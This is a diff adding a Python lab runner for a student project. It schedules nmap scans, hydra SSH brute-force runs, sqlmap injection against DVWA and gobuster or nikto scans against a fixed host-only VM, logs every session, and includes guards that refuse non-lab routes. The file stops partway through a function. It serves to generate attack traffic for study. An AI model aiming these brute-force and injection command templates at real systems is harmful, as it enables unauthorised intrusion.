@@ -1,0 +1,1855 @@
+#!/usr/bin/env python3
+"""Lab attack runner for the CyberLedger graduation-project lab.
+
+Runs a fixed set of attack templates against the team's own victim VM on an
+isolated VirtualBox host-only network (192.168.56.0/24) and writes an honest
+notes.csv row after every session finishes.
+
+Standard library only. The target address is a constant in this file and is
+never read from CLI arguments, environment variables or the config file.
+"""
+
+from __future__ import annotations
+
+import argparse
+import copy
+import csv
+import html
+import http.cookiejar
+import ipaddress
+import json
+import os
+import random
+import re
+import shlex
+import shutil
+import signal
+import socket
+import subprocess
+import sys
+import threading
+import time
+import urllib.parse
+import urllib.request
+from dataclasses import dataclass, field
+from datetime import date, datetime, time as dt_time, timedelta
+from pathlib import Path
+from typing import Any, Callable, Iterable, Sequence
+
+TARGET_IP = "192.168.56.102"
+SAFETY_RETRY_SECONDS = 300
+LAB_SUBNET = ipaddress.IPv4Network("192.168.56.0/24")
+LABELS = ("port_scan", "brute_force", "slow_brute_force", "sql_injection", "web_scan")
+CSV_HEADER = ["start", "end", "from_ip", "label", "tool_and_command", "notes"]
+CSV_TIME_FORMAT = "%Y-%m-%d %H:%M"
+MIN_GAP_MINUTES = 65
+MIN_SESSIONS_PER_LABEL_PER_DAY = 2
+STATE_VERSION = 1
+DEFAULT_CONFIG_PATH = Path(__file__).with_name("config.json")
+
+# Default wordlist paths shipped by Kali Linux.
+KALI_ROCKYOU = "/usr/share/wordlists/rockyou.txt"
+KALI_DIRB_COMMON = "/usr/share/wordlists/dirb/common.txt"
+
+DEFAULT_SESSION_TIMEOUTS_MINUTES = {
+    "port_scan": 15,
+    "brute_force": 20,
+    "slow_brute_force": 45,
+    "sql_injection": 15,
+    "web_scan": 15,
+}
+DEFAULT_ESTIMATED_DURATIONS_MINUTES = {
+    "port_scan": 5,
+    "brute_force": 8,
+    "slow_brute_force": 32,
+    "sql_injection": 5,
+    "web_scan": 5,
+}
+
+FORBIDDEN_CONFIG_KEYS = {
+    "target",
+    "target_ip",
+    "target_host",
+    "host",
+    "host_ip",
+    "victim",
+    "victim_ip",
+    "destination",
+}
+DVWA_BASE_PATH_RE = re.compile(r"/(?:[A-Za-z0-9._-]+(?:/[A-Za-z0-9._-]+)*)?")
+USERNAME_RE = re.compile(r"[A-Za-z0-9._-]+")
+HYDRA_SUCCESS_RE = re.compile(
+    r"\[\d+\]\[ssh\]\s+host:\s+\S+\s+login:\s+(\S+)\s+password:\s+(\S+)"
+)
+
+
+class ConfigError(RuntimeError):
+    """Raised for invalid or unsafe configuration."""
+
+
+class SafetyError(RuntimeError):
+    """Raised when the lab safety guard refuses to run."""
+
+
+class StateError(RuntimeError):
+    """Raised when the resume state file cannot be trusted."""
+
+
+class DvwaError(RuntimeError):
+    """Raised when logging in to DVWA fails."""
+
+
+class CommandError(RuntimeError):
+    """Raised when an attack command cannot be built."""
+
+
+# ---------------------------------------------------------------------------
+# Configuration
+# ---------------------------------------------------------------------------
+
+
+@dataclass(frozen=True)
+class ScheduleConfig:
+    end_time: datetime | None = None
+    sessions_per_label_per_day: int = MIN_SESSIONS_PER_LABEL_PER_DAY
+    min_gap_seconds: int = MIN_GAP_MINUTES * 60
+    max_gap_seconds: int = 110 * 60
+    start_jitter_seconds: int = 5 * 60
+
+
+@dataclass(frozen=True)
+class DvwaConfig:
+    base_path: str = "/DVWA"
+    username: str = "admin"
+    password: str = "password"
+
+
+@dataclass(frozen=True)
+class SshConfig:
+    usernames: tuple[str, ...] = ("testuser", "admin", "ubuntu", "msfadmin", "pi")
+    wordlist: Path = Path(KALI_ROCKYOU)
+    valid_password: str | None = None
+    brute_password_min: int = 15
+    brute_password_max: int = 40
+    slow_password_count: int = 30
+    threads: tuple[int, ...] = (4, 8, 16)
+
+
+@dataclass(frozen=True)
+class WebConfig:
+    gobuster_wordlist: Path = Path(KALI_DIRB_COMMON)
+    threads: tuple[int, ...] = (10, 20, 30)
+
+
+@dataclass(frozen=True)
+class OutputConfig:
+    notes_csv: Path = Path("notes.csv")
+    jsonl_log: Path = Path("sessions.jsonl")
+    state_file: Path = Path("state.json")
+    session_log_dir: Path = Path("session_logs")
+
+
+@dataclass(frozen=True)
+class Config:
+    schedule: ScheduleConfig
+    dvwa: DvwaConfig
+    ssh: SshConfig
+    web: WebConfig
+    output: OutputConfig
+    timeouts_seconds: dict[str, int]
+    estimated_durations_seconds: dict[str, int]
+    config_dir: Path
+
+    @classmethod
+    def defaults(cls, config_dir: Path = Path(".")) -> "Config":
+        return cls(
+            schedule=ScheduleConfig(),
+            dvwa=DvwaConfig(),
+            ssh=SshConfig(),
+            web=WebConfig(),
+            output=OutputConfig(
+                notes_csv=config_dir / "notes.csv",
+                jsonl_log=config_dir / "sessions.jsonl",
+                state_file=config_dir / "state.json",
+                session_log_dir=config_dir / "session_logs",
+            ),
+            timeouts_seconds={
+                k: v * 60 for k, v in DEFAULT_SESSION_TIMEOUTS_MINUTES.items()
+            },
+            estimated_durations_seconds={
+                k: v * 60 for k, v in DEFAULT_ESTIMATED_DURATIONS_MINUTES.items()
+            },
+            config_dir=config_dir,
+        )
+
+
+def _reject_forbidden_keys(node: Any, trail: str = "") -> None:
+    if isinstance(node, dict):
+        for key, value in node.items():
+            where = f"{trail}.{key}" if trail else str(key)
+            if str(key).strip().lower() in FORBIDDEN_CONFIG_KEYS:
+                raise ConfigError(
+                    f"config key '{where}' is not allowed: "
+                    f"the target is fixed to {TARGET_IP} and cannot be configured"
+                )
+            _reject_forbidden_keys(value, where)
+    elif isinstance(node, list):
+        for index, value in enumerate(node):
+            _reject_forbidden_keys(value, f"{trail}[{index}]")
+
+
+def _check_keys(node: Any, allowed: set[str], where: str) -> dict[str, Any]:
+    if node is None:
+        return {}
+    if not isinstance(node, dict):
+        raise ConfigError(f"{where} must be a JSON object")
+    unknown = sorted(set(node) - allowed)
+    if unknown:
+        raise ConfigError(f"unknown key(s) in {where}: {', '.join(unknown)}")
+    return node
+
+
+def _section(raw: dict[str, Any], key: str, allowed: set[str]) -> dict[str, Any]:
+    return _check_keys(raw.get(key), allowed, key)
+
+
+def _int_value(value: Any, name: str, *, minimum: int = 0) -> int:
+    if isinstance(value, bool) or not isinstance(value, int):
+        raise ConfigError(f"{name} must be an integer")
+    if value < minimum:
+        raise ConfigError(f"{name} must be >= {minimum}")
+    return value
+
+
+def _int_list(value: Any, name: str) -> tuple[int, ...]:
+    if not isinstance(value, list) or not value:
+        raise ConfigError(f"{name} must be a non-empty list of integers")
+    return tuple(_int_value(item, name, minimum=1) for item in value)
+
+
+def _resolve_path(value: Any, name: str, config_dir: Path) -> Path:
+    if not isinstance(value, str) or not value.strip():
+        raise ConfigError(f"{name} must be a non-empty path string")
+    path = Path(value).expanduser()
+    if not path.is_absolute():
+        path = config_dir / path
+    return Path(os.path.normpath(str(path)))
+
+
+def _normalize_base_path(value: Any) -> str:
+    if not isinstance(value, str) or not value.strip():
+        raise ConfigError("dvwa.base_path must be a local path like /DVWA")
+    base = value.strip()
+    while len(base) > 1 and base.endswith("/"):
+        base = base[:-1]
+    if (
+        not DVWA_BASE_PATH_RE.fullmatch(base)
+        or ".." in base.split("/")
+        or any(part in (".", "") for part in base.split("/")[1:])
+    ):
+        raise ConfigError(
+            "dvwa.base_path must be a local path like /DVWA "
+            "(no host, scheme, query or '..')"
+        )
+    return base
+
+
+def load_config(path: Path | str) -> Config:
+    path = Path(path)
+    try:
+        raw = json.loads(path.read_text(encoding="utf-8"))
+    except FileNotFoundError as exc:
+        raise ConfigError(f"config file not found: {path}") from exc
+    except json.JSONDecodeError as exc:
+        raise ConfigError(f"config file {path} is not valid JSON: {exc}") from exc
+    except OSError as exc:
+        raise ConfigError(f"cannot read config file {path}: {exc}") from exc
+    if not isinstance(raw, dict):
+        raise ConfigError("config root must be a JSON object")
+    _reject_forbidden_keys(raw)
+    _check_keys(
+        raw,
+        {
+            "end_time",
+            "schedule",
+            "dvwa",
+            "ssh",
+            "web",
+            "timeouts_minutes",
+            "estimated_durations_minutes",
+            "output",
+        },
+        "config",
+    )
+    config_dir = path.resolve().parent
+
+    end_time: datetime | None = None
+    end_raw = raw.get("end_time")
+    if end_raw is not None:
+        if not isinstance(end_raw, str) or not end_raw.strip():
+            raise ConfigError("end_time must be a local time string or null")
+        text = end_raw.strip()
+        if text.endswith("Z") or re.search(r"[+-]\d\d:\d\d$", text):
+            raise ConfigError(
+                "end_time must be local time without a timezone offset "
+                "(the VM's local clock is used)"
+            )
+        try:
+            end_time = datetime.fromisoformat(text)
+        except ValueError as exc:
+            raise ConfigError(
+                f"end_time must look like '2026-12-23 18:00': {exc}"
+            ) from exc
+        if end_time.tzinfo is not None:
+            raise ConfigError("end_time must be local time without a timezone offset")
+
+    sched_raw = _section(
+        raw,
+        "schedule",
+        {
+            "sessions_per_label_per_day",
+            "min_gap_minutes",
+            "max_gap_minutes",
+            "start_jitter_minutes",
+        },
+    )
+    per_day = _int_value(
+        sched_raw.get("sessions_per_label_per_day", 2),
+        "schedule.sessions_per_label_per_day",
+        minimum=1,
+    )
+    if per_day < MIN_SESSIONS_PER_LABEL_PER_DAY:
+        raise ConfigError(
+            f"schedule.sessions_per_label_per_day must be >= "
+            f"{MIN_SESSIONS_PER_LABEL_PER_DAY}"
+        )
+    min_gap_minutes = _int_value(
+        sched_raw.get("min_gap_minutes", MIN_GAP_MINUTES),
+        "schedule.min_gap_minutes",
+        minimum=1,
+    )
+    if min_gap_minutes < MIN_GAP_MINUTES:
+        raise ConfigError(f"schedule.min_gap_minutes must be >= {MIN_GAP_MINUTES}")
+    max_gap_minutes = _int_value(
+        sched_raw.get("max_gap_minutes", 110), "schedule.max_gap_minutes", minimum=1
+    )
+    if max_gap_minutes < min_gap_minutes:
+        raise ConfigError(
+            "schedule.max_gap_minutes must be >= schedule.min_gap_minutes"
+        )
+    start_jitter_minutes = _int_value(
+        sched_raw.get("start_jitter_minutes", 5),
+        "schedule.start_jitter_minutes",
+        minimum=0,
+    )
+
+    dvwa_raw = _section(raw, "dvwa", {"base_path", "username", "password"})
+    base_path = _normalize_base_path(dvwa_raw.get("base_path", "/DVWA"))
+    dvwa_username = dvwa_raw.get("username", "admin")
+    dvwa_password = dvwa_raw.get("password", "password")
+    if not isinstance(dvwa_username, str) or not dvwa_username:
+        raise ConfigError("dvwa.username must be a non-empty string")
+    if not isinstance(dvwa_password, str) or not dvwa_password:
+        raise ConfigError("dvwa.password must be a non-empty string")
+
+    ssh_raw = _section(
+        raw,
+        "ssh",
+        {
+            "usernames",
+            "wordlist",
+            "valid_password",
+            "brute_password_min",
+            "brute_password_max",
+            "slow_password_count",
+            "threads",
+        },
+    )
+    usernames_raw = ssh_raw.get(
+        "usernames", ["testuser", "admin", "ubuntu", "msfadmin", "pi"]
+    )
+    if not isinstance(usernames_raw, list) or not usernames_raw:
+        raise ConfigError("ssh.usernames must be a non-empty list")
+    usernames: list[str] = []
+    for name in usernames_raw:
+        if not isinstance(name, str) or not USERNAME_RE.fullmatch(name):
+            raise ConfigError(f"ssh.usernames contains an invalid name: {name!r}")
+        usernames.append(name)
+    ssh_wordlist = _resolve_path(
+        ssh_raw.get("wordlist", KALI_ROCKYOU), "ssh.wordlist", config_dir
+    )
+    valid_password = ssh_raw.get("valid_password")
+    if valid_password is not None:
+        if not isinstance(valid_password, str) or not valid_password:
+            raise ConfigError("ssh.valid_password must be a non-empty string or null")
+        if any(ch in valid_password for ch in "\r\n"):
+            raise ConfigError("ssh.valid_password must be a single line")
+    brute_min = _int_value(
+        ssh_raw.get("brute_password_min", 15), "ssh.brute_password_min", minimum=1
+    )
+    brute_max = _int_value(
+        ssh_raw.get("brute_password_max", 40), "ssh.brute_password_max", minimum=1
+    )
+    if brute_max < brute_min:
+        raise ConfigError("ssh.brute_password_max must be >= ssh.brute_password_min")
+    slow_count = _int_value(
+        ssh_raw.get("slow_password_count", 30), "ssh.slow_password_count", minimum=1
+    )
+    ssh_threads = _int_list(ssh_raw.get("threads", [4, 8, 16]), "ssh.threads")
+
+    web_raw = _section(raw, "web", {"gobuster_wordlist", "threads"})
+    gobuster_wordlist = _resolve_path(
+        web_raw.get("gobuster_wordlist", KALI_DIRB_COMMON),
+        "web.gobuster_wordlist",
+        config_dir,
+    )
+    web_threads = _int_list(web_raw.get("threads", [10, 20, 30]), "web.threads")
+
+    timeouts_raw = _section(
+        raw, "timeouts_minutes", set(LABELS)
+    )
+    timeouts_seconds: dict[str, int] = {}
+    for label in LABELS:
+        minutes = _int_value(
+            timeouts_raw.get(label, DEFAULT_SESSION_TIMEOUTS_MINUTES[label]),
+            f"timeouts_minutes.{label}",
+            minimum=1,
+        )
+        timeouts_seconds[label] = minutes * 60
+
+    durations_raw = _section(
+        raw, "estimated_durations_minutes", set(LABELS)
+    )
+    estimated_seconds: dict[str, int] = {}
+    for label in LABELS:
+        minutes = _int_value(
+            durations_raw.get(label, DEFAULT_ESTIMATED_DURATIONS_MINUTES[label]),
+            f"estimated_durations_minutes.{label}",
+            minimum=1,
+        )
+        estimated_seconds[label] = minutes * 60
+
+    output_raw = _section(
+        raw,
+        "output",
+        {"notes_csv", "jsonl_log", "state_file", "session_log_dir"},
+    )
+    output = OutputConfig(
+        notes_csv=_resolve_path(
+            output_raw.get("notes_csv", "notes.csv"), "output.notes_csv", config_dir
+        ),
+        jsonl_log=_resolve_path(
+            output_raw.get("jsonl_log", "sessions.jsonl"),
+            "output.jsonl_log",
+            config_dir,
+        ),
+        state_file=_resolve_path(
+            output_raw.get("state_file", "state.json"),
+            "output.state_file",
+            config_dir,
+        ),
+        session_log_dir=_resolve_path(
+            output_raw.get("session_log_dir", "session_logs"),
+            "output.session_log_dir",
+            config_dir,
+        ),
+    )
+
+    min_gap_seconds = min_gap_minutes * 60
+    max_gap_seconds = max_gap_minutes * 60
+    session_count = len(LABELS) * per_day
+    day_required = sum(estimated_seconds.values()) * per_day + (
+        session_count - 1
+    ) * min_gap_seconds
+    if day_required > 24 * 60 * 60:
+        raise ConfigError(
+            "schedule cannot fit "
+            f"{session_count} daily sessions with a {min_gap_minutes}-minute gap "
+            "into one calendar day; lower the gaps or estimates"
+        )
+
+    return Config(
+        schedule=ScheduleConfig(
+            end_time=end_time,
+            sessions_per_label_per_day=per_day,
+            min_gap_seconds=min_gap_seconds,
+            max_gap_seconds=max_gap_seconds,
+            start_jitter_seconds=start_jitter_minutes * 60,
+        ),
+        dvwa=DvwaConfig(
+            base_path=base_path, username=dvwa_username, password=dvwa_password
+        ),
+        ssh=SshConfig(
+            usernames=tuple(usernames),
+            wordlist=ssh_wordlist,
+            valid_password=valid_password,
+            brute_password_min=brute_min,
+            brute_password_max=brute_max,
+            slow_password_count=slow_count,
+            threads=ssh_threads,
+        ),
+        web=WebConfig(
+            gobuster_wordlist=gobuster_wordlist, threads=web_threads
+        ),
+        output=output,
+        timeouts_seconds=timeouts_seconds,
+        estimated_durations_seconds=estimated_seconds,
+        config_dir=config_dir,
+    )
+
+
+# ---------------------------------------------------------------------------
+# Safety guard
+# ---------------------------------------------------------------------------
+
+
+@dataclass(frozen=True)
+class InterfaceAddress:
+    name: str
+    address: ipaddress.IPv4Address
+    prefixlen: int
+
+    @property
+    def network(self) -> ipaddress.IPv4Network:
+        return ipaddress.IPv4Network(f"{self.address}/{self.prefixlen}", strict=False)
+
+
+@dataclass(frozen=True)
+class SafetyReport:
+    interface: str
+    attacker_ip: str
+    route_output: str
+    reachable_port: int
+    target_ip: str = TARGET_IP
+
+
+def _run_ip(argv: Sequence[str]) -> str:
+    try:
+        result = subprocess.run(
+            list(argv),
+            shell=False,
+            check=False,
+            capture_output=True,
+            text=True,
+            timeout=10,
+        )
+    except (OSError, subprocess.SubprocessError) as exc:
+        raise SafetyError(f"cannot run {' '.join(argv)}: {exc}") from exc
+    if result.returncode != 0:
+        detail = (result.stderr or result.stdout).strip()
+        raise SafetyError(
+            f"command failed ({result.returncode}): {' '.join(argv)}: {detail}"
+        )
+    return result.stdout
+
+
+def parse_ipv4_interfaces(output: str) -> list[InterfaceAddress]:
+    interfaces: list[InterfaceAddress] = []
+    pattern = re.compile(
+        r"^\d+:\s+([^\s:@]+)(?:@\S+)?\s+inet\s+"
+        r"(\d{1,3}(?:\.\d{1,3}){3})/(\d{1,2})"
+    )
+    for line in output.splitlines():
+        match = pattern.search(line.strip())
+        if not match:
+            continue
+        name, address, prefix = match.groups()
+        try:
+            interfaces.append(
+                InterfaceAddress(
+                    name=name,
+                    address=ipaddress.IPv4Address(address),
+                    prefixlen=int(prefix),
+                )
+            )
+        except ValueError:
+            continue
+    return interfaces
+
+
+def parse_route_dev(output: str) -> str | None:
+    match = re.search(r"\bdev\s+(\S+)", output)
+    return match.group(1) if match else None
+
+
+def parse_route_src(output: str) -> str | None:
+    match = re.search(r"\bsrc\s+(\d{1,3}(?:\.\d{1,3}){3})", output)
+    return match.group(1) if match else None
+
+
+def parse_default_route_devs(output: str) -> set[str]:
+    devs: set[str] = set()
+    for line in output.splitlines():
+        if line.strip().startswith("default"):
+            dev = parse_route_dev(line)
+            if dev:
+                devs.add(dev)
+    return devs
+
+
+def _probe_tcp(source_ip: str, port: int) -> bool:
+    try:
+        with socket.create_connection(
+            (TARGET_IP, port), timeout=3.0, source_address=(source_ip, 0)
+        ):
+            return True
+    except OSError:
+        return False
+
+
+def check_safety(
+    *,
+    ip_runner: Callable[[Sequence[str]], str] | None = None,
+    probe: Callable[[str, int], bool] | None = None,
+) -> SafetyReport:
+    """Refuse to run unless the attacker and target are isolated in the lab.
+
+    1. The machine has an IPv4 address inside 192.168.56.0/24.
+    2. ``ip route get 192.168.56.102`` leaves through that host-only
+       interface (and not through a gateway or the default-route interface).
+    3. The target answers on TCP 22 or 80 over that lab interface.
+    """
+    runner = ip_runner or _run_ip
+    prober = probe or _probe_tcp
+
+    interfaces = parse_ipv4_interfaces(
+        runner(["ip", "-o", "-4", "addr", "show"])
+    )
+    lab_interfaces = [i for i in interfaces if i.address in LAB_SUBNET]
+    if not lab_interfaces:
+        raise SafetyError(
+            f"no IPv4 address in {LAB_SUBNET} found; "
+            "connect the host-only lab interface (192.168.56.0/24) first"
+        )
+
+    route_output = runner(["ip", "route", "get", TARGET_IP])
+    route_dev = parse_route_dev(route_output)
+    if not route_dev:
+        raise SafetyError(
+            f"could not determine the outgoing interface for {TARGET_IP} from "
+            f"'ip route get': {route_output.strip()!r}"
+        )
+    if re.search(r"\bvia\s+\S+", route_output):
+        raise SafetyError(
+            f"route to {TARGET_IP} goes through a gateway "
+            f"({route_output.strip()!r}); refusing to leave the lab interface"
+        )
+    lab_by_name = {i.name: i for i in lab_interfaces}
+    if route_dev not in lab_by_name:
+        raise SafetyError(
+            f"route to {TARGET_IP} leaves through '{route_dev}', not a host-only "
+            f"lab interface ({', '.join(sorted(lab_by_name))})"
+        )
+
+    default_output = runner(["ip", "-4", "route", "show", "default"])
+    default_devs = parse_default_route_devs(default_output)
+    if route_dev in default_devs:
+        raise SafetyError(
+            f"interface '{route_dev}' carries the default route; "
+            "refusing to use it as the isolated lab interface"
+        )
+
+    route_src = parse_route_src(route_output)
+    if route_src is not None:
+        try:
+            src_addr = ipaddress.IPv4Address(route_src)
+        except ValueError as exc:
+            raise SafetyError(f"invalid route source address: {route_src}") from exc
+        if src_addr not in LAB_SUBNET:
+            raise SafetyError(
+                f"route source {route_src} is outside {LAB_SUBNET}"
+            )
+        attacker_ip = route_src
+    else:
+        attacker_ip = str(lab_by_name[route_dev].address)
+
+    reachable_port: int | None = None
+    for port in (22, 80):
+        if prober(attacker_ip, port):
+            reachable_port = port
+            break
+    if reachable_port is None:
+        raise SafetyError(
+            f"target {TARGET_IP} did not answer on TCP 22 or 80 via "
+            f"{attacker_ip}; is the victim VM up?"
+        )
+
+    return SafetyReport(
+        interface=route_dev,
+        attacker_ip=attacker_ip,
+        route_output=route_output.strip(),
+        reachable_port=reachable_port,
+    )
+
+
+# ---------------------------------------------------------------------------
+# DVWA login (stdlib HTTP)
+# ---------------------------------------------------------------------------
+
+
+def parse_user_token(page: str) -> str:
+    patterns = (
+        r"<input\b[^>]*\bname\s*=\s*['\"]user_token['\"][^>]*\bvalue\s*=\s*"
+        r"['\"]([^'\"]+)['\"]",
+        r"<input\b[^>]*\bvalue\s*=\s*['\"]([^'\"]+)['\"][^>]*\bname\s*=\s*"
+        r"['\"]user_token['\"]",
+    )
+    for pattern in patterns:
+        match = re.search(pattern, page, re.IGNORECASE | re.DOTALL)
+        if match:
+            return html.unescape(match.group(1))
+    raise DvwaError("DVWA login page did not contain a user_token field")
+
+
+def dvwa_base_url(cfg: DvwaConfig) -> str:
+    return f"http://{TARGET_IP}{cfg.base_path}"
+
+
+def _read_response(response: Any) -> str:
+    try:
+        raw = response.read()
+    finally:
+        close = getattr(response, "close", None)
+        if close is not None:
+            close()
+    if isinstance(raw, bytes):
+        return raw.decode("utf-8", errors="replace")
+    return str(raw)
+
+
+def _dvwa_is_low(page: str) -> bool:
+    return re.search(r"Security\s+Level:\s*low\b", page, re.IGNORECASE) is not None
+
+
+def dvwa_login(
+    cfg: DvwaConfig,
+    *,
+    opener: Any | None = None,
+    cookie_jar: http.cookiejar.CookieJar | None = None,
+    timeout: float = 10.0,
+) -> str:
+    """Log in to DVWA, set security to low, and return the Cookie header."""
+    base = dvwa_base_url(cfg)
+    jar = cookie_jar if cookie_jar is not None else http.cookiejar.CookieJar()
+    if opener is None:
+        opener = urllib.request.build_opener(
+            urllib.request.HTTPCookieProcessor(jar)
+        )
+
+    login_page = _read_response(opener.open(f"{base}/login.php", timeout=timeout))
+    token = parse_user_token(login_page)
+    form = urllib.parse.urlencode(
+        {
+            "username": cfg.username,
+            "password": cfg.password,
+            "Login": "Login",
+            "user_token": token,
+        }
+    ).encode("utf-8")
+    login_result = _read_response(
+        opener.open(f"{base}/login.php", data=form, timeout=timeout)
+    )
+    if re.search(r"Login\s+failed", login_result, re.IGNORECASE):
+        raise DvwaError("DVWA login failed: check dvwa.username and dvwa.password")
+
+    security_page = _read_response(
+        opener.open(f"{base}/security.php", timeout=timeout)
+    )
+    security_fields: dict[str, str] = {
+        "security": "low",
+        "seclev": "1",
+        "phpids": "0",
+    }
+    try:
+        security_fields["user_token"] = parse_user_token(security_page)
+    except DvwaError:
+        pass
+    security_body = urllib.parse.urlencode(security_fields).encode("utf-8")
+    _read_response(
+        opener.open(f"{base}/security.php", data=security_body, timeout=timeout)
+    )
+
+    index_page = _read_response(opener.open(f"{base}/index.php", timeout=timeout))
+    if not _dvwa_is_low(index_page):
+        # Older DVWA builds store the level from a GET parameter instead.
+        _read_response(
+            opener.open(
+                f"{base}/security.php?security=low&seclev=1&phpids=0",
+                timeout=timeout,
+            )
+        )
+        index_page = _read_response(
+            opener.open(f"{base}/index.php", timeout=timeout)
+        )
+    if not _dvwa_is_low(index_page):
+        raise DvwaError("could not set DVWA security level to low")
+
+    cookies = [f"{cookie.name}={cookie.value}" for cookie in jar]
+    if not cookies:
+        raise DvwaError("DVWA login did not return a session cookie")
+    return "; ".join(cookies)
+
+
+# ---------------------------------------------------------------------------
+# Attack command templates (fixed argvs, never a shell)
+# ---------------------------------------------------------------------------
+
+
+@dataclass(frozen=True)
+class CommandPlan:
+    label: str
+    argv: list[str]
+    files: dict[Path, str] = field(default_factory=dict)
+    extra: dict[str, Any] = field(default_factory=dict)
+
+
+def _running_as_root() -> bool:
+    geteuid = getattr(os, "geteuid", None)
+    return bool(geteuid is not None and geteuid() == 0)
+
+
+def build_port_scan_argv(
+    rng: random.Random, *, can_syn_scan: bool = True
+) -> list[str]:
+    # nmap -sS (SYN scan) needs root; without it nmap quits immediately, which
+    # would leave a port_scan row in notes.csv with no scan traffic behind it.
+    scan_types = ("-sS", "-sT", "-sV") if can_syn_scan else ("-sT", "-sV")
+    scan_type = rng.choice(scan_types)
+    timing = rng.choice(("-T2", "-T3", "-T4"))
+    if scan_type == "-sS":
+        ports = rng.choice(("100", "500", "1000"))
+        return [
+            "nmap",
+            scan_type,
+            timing,
+            "--top-ports",
+            ports,
+            "--max-retries",
+            rng.choice(("1", "2")),
+            "--host-timeout",
+            "8m",
+            "-n",
+            TARGET_IP,
+        ]
+    if scan_type == "-sT":
+        ports = rng.choice(("1-512", "1-1024", "1-2048"))
+        return [
+            "nmap",
+            scan_type,
+            timing,
+            "-p",
+            ports,
+            "--max-retries",
+            rng.choice(("1", "2")),
+            "--host-timeout",
+            "8m",
+            "-n",
+            TARGET_IP,
+        ]
+    ports = rng.choice(("50", "100", "200"))
+    return [
+        "nmap",
+        scan_type,
+        timing,
+        "--top-ports",
+        ports,
+        "--version-light",
+        "--max-retries",
+        "1",
+        "--host-timeout",
+        "10m",
+        "-n",
+        TARGET_IP,
+    ]
+
+
+def sample_wordlist(
+    path: Path, count: int, rng: random.Random, *, max_lines: int = 20000
+) -> list[str]:
+    words: list[str] = []
+    try:
+        with Path(path).open("r", encoding="utf-8", errors="ignore") as handle:
+            for index, line in enumerate(handle):
+                if index >= max_lines:
+                    break
+                word = line.strip()
+                if word:
+                    words.append(word)
+    except OSError as exc:
+        raise CommandError(f"cannot read wordlist {path}: {exc}") from exc
+    if not words:
+        raise CommandError(f"wordlist {path} is empty")
+    if len(words) <= count:
+        return words
+    return rng.sample(words, count)
+
+
+def _hydra_password_list(
+    cfg: SshConfig,
+    rng: random.Random,
+    *,
+    count: int,
+    append_valid: bool,
+) -> tuple[list[str], bool]:
+    valid = cfg.valid_password
+    words = sample_wordlist(cfg.wordlist, count, rng)
+    if valid is not None:
+        words = [word for word in words if word != valid]
+    included_valid = bool(append_valid and valid is not None)
+    if included_valid:
+        words.append(valid)
+        return words, True
+    return words[:count], False
+
+
+def _hydra_argv(username: str, password_file: str, *, threads: int | None) -> list[str]:
+    argv = ["hydra", "-I", "-l", username, "-P", password_file]
+    if threads is None:
+        argv.extend(["-t", "1", "-W", "60", "-V", f"ssh://{TARGET_IP}"])
+    else:
+        argv.extend(
+            ["-t", str(threads), "-f", "-V", f"ssh://{TARGET_IP}"]
+        )
+    return argv
+
+
+def build_brute_force_plan(
+    cfg: Config, rng: random.Random, work_dir: Path, *, dry_run: bool = False
+) -> CommandPlan:
+    username = rng.choice(cfg.ssh.usernames)
+    threads = rng.choice(cfg.ssh.threads)
+    include_valid_roll = rng.random() < 0.5
+    if dry_run:
+        password_file = work_dir / "brute_force_passwords.txt"
+        argv = _hydra_argv(username, str(password_file), threads=threads)
+        return CommandPlan(
+            label="brute_force",
+            argv=argv,
+            files={},
+            extra={
+                "username": username,
+                "threads": threads,
+                "include_valid_password": bool(
+                    include_valid_roll and cfg.ssh.valid_password is not None
+                ),
+                "dry_run": True,
+            },
+        )
+    count = rng.randint(cfg.ssh.brute_password_min, cfg.ssh.brute_password_max)
+    words, included_valid = _hydra_password_list(
+        cfg.ssh, rng, count=count, append_valid=include_valid_roll
+    )
+    password_file = work_dir / "brute_force_passwords.txt"
+    argv = _hydra_argv(username, str(password_file), threads=threads)
+    return CommandPlan(
+        label="brute_force",
+        argv=argv,
+        files={password_file: "\n".join(words) + "\n"},
+        extra={
+            "username": username,
+            "threads": threads,
+            "include_valid_password": included_valid,
+            "password_count": len(words),
+        },
+    )
+
+
+def build_slow_brute_force_plan(
+    cfg: Config, rng: random.Random, work_dir: Path, *, dry_run: bool = False
+) -> CommandPlan:
+    username = rng.choice(cfg.ssh.usernames)
+    if dry_run:
+        password_file = work_dir / "slow_brute_force_passwords.txt"
+        return CommandPlan(
+            label="slow_brute_force",
+            argv=_hydra_argv(username, str(password_file), threads=None),
+            files={},
+            extra={"username": username, "dry_run": True},
+        )
+    words, _ = _hydra_password_list(
+        cfg.ssh, rng, count=cfg.ssh.slow_password_count, append_valid=False
+    )
+    password_file = work_dir / "slow_brute_force_passwords.txt"
+    return CommandPlan(
+        label="slow_brute_force",
+        argv=_hydra_argv(username, str(password_file), threads=None),
+        files={password_file: "\n".join(words) + "\n"},
+        extra={"username": username, "password_count": len(words)},
+    )
+
+
+def build_sql_injection_argv(
+    cfg: Config,
+    rng: random.Random,
+    dvwa_cookie: str,
+    work_dir: Path,
+) -> list[str]:
+    base = dvwa_base_url(cfg.dvwa)
+    target_url = f"{base}/vulnerabilities/sqli/?id=1&Submit=Submit"
+    level = rng.randint(1, 3)
+    risk = rng.randint(1, 2)
+    threads = rng.randint(2, 5)
+    timeout = rng.choice((10, 15, 20))
+    retries = rng.randint(1, 2)
+    output_dir = work_dir / "sqlmap"
+    return [
+        "sqlmap",
+        "-u",
+        target_url,
+        f"--cookie={dvwa_cookie}",
+        "--batch",
+        "--random-agent",
+        f"--level={level}",
+        f"--risk={risk}",
+        f"--threads={threads}",
+        f"--timeout={timeout}",
+        f"--retries={retries}",
+        "--flush-session",
+        f"--output-dir={output_dir}",
+    ]
+
+
+def build_web_scan_argv(
+    cfg: Config,
+    rng: random.Random,
+    *,
+    which: Callable[[str], str | None] | None = None,
+    dry_run: bool = False,
+) -> list[str]:
+    lookup = which or shutil.which
+    gobuster = lookup("gobuster")
+    nikto = lookup("nikto")
+    url = f"http://{TARGET_IP}/"
+    if gobuster is not None or nikto is None:
+        if gobuster is None and not dry_run:
+            raise CommandError(
+                "web scanner not found on PATH: install gobuster or nikto"
+            )
+        threads = rng.choice(cfg.web.threads)
+        timeout = rng.choice((5, 10, 15))
+        return [
+            "gobuster",
+            "dir",
+            "-u",
+            url,
+            "-w",
+            str(cfg.web.gobuster_wordlist),
+            "-t",
+            str(threads),
+            "--timeout",
+            f"{timeout}s",
+            "-q",
+        ]
+    tuning = rng.choice(("123bde", "123456789", "x", "b"))
+    return ["nikto", "-h", url, "-Tuning", tuning, "-nointeractive"]
+
+
+def build_command_plan(
+    label: str,
+    cfg: Config,
+    rng: random.Random,
